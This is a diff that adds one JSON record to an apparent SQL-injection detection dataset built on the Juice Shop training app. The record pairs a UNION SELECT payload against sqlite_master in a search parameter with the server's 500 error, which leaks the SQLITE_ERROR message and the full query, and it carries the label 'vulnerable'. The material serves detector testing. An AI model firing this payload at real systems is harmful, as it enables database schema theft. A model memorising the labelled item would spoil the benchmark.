@@ -1,0 +1,112 @@
+{
+  "id": "JS-SQLI-L001",
+  "family": "sql_injection",
+  "label": "vulnerable",
+  "reference": "https://github.com/juice-shop/juice-shop/blob/master/data/static/challenges.yml",
+  "description": "dbSchemaChallenge: UNION SELECT với 9 cột (sai số cột) làm server trả 500 kèm chữ ký SQLITE_ERROR trong thân response, tức payload SQL trong tham số q được đưa vào câu lệnh. Nhãn sửa 28/11: bản đầu tôi ghi là 'không có chữ ký DBMS' — đọc lại response thì có SQLITE_ERROR, nên dấu hiệu đúng là error-based.",
+  "transaction": {
+    "request": {
+      "method": "GET",
+      "url": "http://127.0.0.1:3000/rest/products/search?q=qwert%27%29%29%20UNION%20SELECT%20sql%2C2%2C3%2C4%2C5%2C6%2C7%2C8%2C9%20FROM%20sqlite_master--",
+      "headers": {
+        "Host": "127.0.0.1:3000",
+        "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+        "Accept-Encoding": "identity",
+        "Accept": "application/json",
+        "Connection": "keep-alive"
+      },
+      "header_entries": [
+        {
+          "name": "Host",
+          "value": "127.0.0.1:3000"
+        },
+        {
+          "name": "User-Agent",
+          "value": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36"
+        },
+        {
+          "name": "Accept-Encoding",
+          "value": "identity"
+        },
+        {
+          "name": "Accept",
+          "value": "application/json"
+        },
+        {
+          "name": "Connection",
+          "value": "keep-alive"
+        }
+      ],
+      "body": null,
+      "parameters": {}
+    },
+    "response": {
+      "status_code": 500,
+      "headers": {
+        "Access-Control-Allow-Origin": "*",
+        "X-Content-Type-Options": "nosniff",
+        "X-Frame-Options": "SAMEORIGIN",
+        "Feature-Policy": "payment 'self'",
+        "X-Recruiting": "/#/jobs",
+        "Content-Type": "application/json; charset=utf-8",
+        "Vary": "Accept-Encoding",
+        "Date": "Sat, 28 Nov 2026 15:02:26 GMT",
+        "Connection": "keep-alive",
+        "Keep-Alive": "timeout=5"
+      },
+      "header_entries": [
+        {
+          "name": "Access-Control-Allow-Origin",
+          "value": "*"
+        },
+        {
+          "name": "X-Content-Type-Options",
+          "value": "nosniff"
+        },
+        {
+          "name": "X-Frame-Options",
+          "value": "SAMEORIGIN"
+        },
+        {
+          "name": "Feature-Policy",
+          "value": "payment 'self'"
+        },
+        {
+          "name": "X-Recruiting",
+          "value": "/#/jobs"
+        },
+        {
+          "name": "Content-Type",
+          "value": "application/json; charset=utf-8"
+        },
+        {
+          "name": "Vary",
+          "value": "Accept-Encoding"
+        },
+        {
+          "name": "Date",
+          "value": "Sat, 28 Nov 2026 15:02:26 GMT"
+        },
+        {
+          "name": "Connection",
+          "value": "keep-alive"
+        },
+        {
+          "name": "Keep-Alive",
+          "value": "timeout=5"
+        }
+      ],
+      "body": "{\n  \"error\": {\n    \"message\": \"SQLITE_ERROR: SELECTs to the left and right of UNION do not have the same number of result columns\",\n    \"stack\": \"Error: SQLITE_ERROR: SELECTs to the left and right of UNION do not have the same number of result columns\",\n    \"errno\": 1,\n    \"code\": \"SQLITE_ERROR\",\n    \"sql\": \"SELECT * FROM Products WHERE ((name LIKE '%qwert')) UNION SELECT sql,2,3,4,5,6,7,8,9 FROM sqlite_master--%' OR description LIKE '%qwert')) UNION SELECT sql,2,3,4,5,6,7,8,9 FROM sqlite_master--%') AND deletedAt IS NULL) ORDER BY name\"\n  }\n}",
+      "response_time_ms": null,
+      "time_to_first_byte_ms": null,
+      "request_sent_at": null,
+      "response_time_source": null
+    }
+  },
+  "expected": [
+    "SQL Injection (error-based indicator)"
+  ],
+  "dataset": "juice_shop",
+  "captured_at": "2026-11-28T22:02:26.794070+07:00",
+  "collected_by": "Đặng Đức Tài (thu bằng Claude Code)"
+}
